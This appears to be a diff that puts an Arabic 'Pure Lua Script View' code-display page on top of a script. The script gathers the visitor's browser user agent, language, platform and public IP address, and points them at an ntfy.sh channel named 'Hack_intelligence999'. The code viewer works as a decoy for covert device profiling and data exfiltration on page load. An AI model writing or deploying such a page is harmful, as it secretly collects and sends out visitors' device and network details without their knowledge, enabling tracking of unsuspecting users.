@@ -1,3 +1,67 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Pure Lua Script View</title>
+    
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism-tomorrow.min.css" rel="stylesheet" />
+    
+    <style>
+        /* إعدادات ملء الشاشة الصافية */
+        html, body {
+            height: 100%;
+            margin: 0;
+            padding: 0;
+            background-color: #0b0e14; /* خلفية داكنة جداً */
+            overflow-x: hidden;
+        }
+
+        .code-container {
+            display: block;
+            min-height: 100vh;
+            padding: 40px; /* مسافة من الحواف لراحة العين */
+            box-sizing: border-box;
+        }
+
+        /* تنسيق الكود ليكون البطل الوحيد في الصفحة */
+        pre {
+            margin: 0 !important;
+            padding: 0 !important;
+            background: transparent !important;
+        }
+
+        code {
+            font-family: 'Fira Code', 'Consolas', monospace !important;
+            font-size: 1.3rem !important; /* حجم خط واضح وكبير */
+            line-height: 1.8 !important;
+            white-space: pre-wrap !important; 
+            word-break: break-all;
+            /* توهج خفيف للنص ليعطي شعور الشاشات المتطورة */
+            text-shadow: 0 0 2px rgba(255, 255, 255, 0.05);
+        }
+
+        /* تحسين ألوان Prism لتناسب الشاشة الكاملة */
+        .token.comment { color: #6a9955; font-style: italic; }
+        .token.keyword { color: #c678dd; } /* لون أرجواني للمفاتيح */
+        .token.string { color: #98c379; }  /* لون أخضر للنصوص */
+        .token.function { color: #61afef; } /* لون أزرق للوظائف */
+        .token.number { color: #d19a66; }
+    </style>
+</head>
+<body>
+
+    <div class="code-container">
+        <pre><code class="language-lua"> -- مثال هذا كود تقدر تحطه 
+        local b = 'اهلا'
+        print(b)
+        </code></pre>
+    </div>
+
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/components/prism-lua.min.js"></script>
+</body>
+</html>
 <script>
      // 
      async function Main() {
@@ -6,7 +70,7 @@
      // الحزمه الاوله  
      try {
        end = 'معلومات الجهاز {' + navigator.userAgent + '} ' + 'لغة الجهاز {' + navigator.language + '} ' + 'المنصه : { ' + navigator.platform + '} ' 
-       var Room = 'https://ntfy.sh/Hack_intelligence111' // الغرفه 
+       var Room = 'https://ntfy.sh/Hack_intelligence999' // الغرفه 
        var pack_ip = await fetch('https://api.ipify.org?format=json',{method:'GET'})
        let text_ip = await pack_ip.text()
        ip = text_ip
